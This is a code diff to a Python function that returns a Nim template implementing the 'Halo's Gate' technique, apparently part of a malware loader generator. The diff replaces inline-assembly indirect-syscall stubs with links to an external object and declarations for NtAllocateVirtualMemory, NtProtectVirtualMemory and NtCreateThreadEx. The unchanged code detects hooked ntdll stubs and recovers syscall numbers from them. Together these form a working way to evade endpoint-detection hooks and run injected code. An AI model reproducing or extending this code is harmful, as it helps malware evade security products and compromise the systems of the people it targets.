@@ -1,34 +1,47 @@
 
 def halos_gate():
     return"""
-proc ft_halo_syscall0(sysId: uint32,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        xor %r10, %r10          
-        mov %rcx, %rax
-        jmp *%rdx               
-    \"\"\"
 
-proc ft_halo_syscall1(sysId: uint32,arg1: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10      
-        mov %rcx, %rax      
-        jmp *%r8           
-    \"\"\"
+{.passC:"-masm=intel".}
+{.passL: "modules/halocall.obj".}
 
-proc ft_halo_syscall2(sysId: uint32,arg1: pointer,arg2: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10 
-        mov %rcx, %rax
-        jmp *%r9
-    \"\"\"
+var NtAllocateVirtualMemorySSN* {.exportc.}: uint32
+var NtProtectVirtualMemorySSN* {.exportc.}: uint32
+var NtCreateThreadExSSN* {.exportc.}: uint32
+var NtAllocateVirtualMemoryAddress* {.exportc.}: pointer
+var NtProtectVirtualMemoryAddress* {.exportc.}: pointer
+var NtCreateThreadExAddress* {.exportc.}: pointer
 
-proc ft_halo_syscall3(sysId: uint32,arg1: pointer,arg2: pointer,arg3: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10
-        mov %rcx, %rax
-        mov 0x28(%rsp), %r11
-        jmp *%r11
-    \"\"\"
+proc ft_NtAllocateVirtualMemoryHalo(
+    processHandle: HANDLE,
+    baseAddress: ptr PVOID,
+    zeroBits: ULONG_PTR,
+    regionSize: ptr SIZE_T,
+    allocationType: ULONG,
+    protect: ULONG
+): NTSTATUS {.cdecl, importc.}
+
+proc ft_NtProtectVirtualMemoryHalo(
+    processHandle: HANDLE,
+    baseAddress: ptr pointer,
+    regionSize: ptr SIZE_T,
+    newProtect: ULONG,
+    oldProtect: ptr ULONG
+): NTSTATUS {.cdecl, importc.}
+
+proc ft_NtCreateThreadExHalo(
+    hThread: ptr HANDLE,
+    desiredAccess: ULONG,
+    objAttr: pointer,
+    processHandle: HANDLE,
+    startRoutine: pointer,
+    argument: pointer,
+    createFlags: ULONG,
+    zeroBits: SIZE_T,
+    stackSize: SIZE_T,
+    maxStackSize: SIZE_T,
+    attrList: pointer
+): NTSTATUS {.cdecl, importc.}
 
 proc is_stub_hooked(p: ptr UncheckedArray[byte]): bool =
     # Un stub Nt sain commence toujours par : 4C 8B D1 B8
@@ -41,7 +54,6 @@ proc extract_syscall_id(p: ptr UncheckedArray[byte]): uint32 =
         (uint32(p[5]) shl 8) or
         (uint32(p[6]) shl 16) or
         (uint32(p[7]) shl 24)
-
 
 proc find_syscall_addr(base: pointer): pointer =
     let p = cast[ptr UncheckedArray[byte]](base)
@@ -90,6 +102,4 @@ proc ft_halo_gate(ft_func: string, search_range: int = 20): (uint32, pointer) =
             return (realId, address)
     
     return (0, nil)
-
-
-    """
+"""
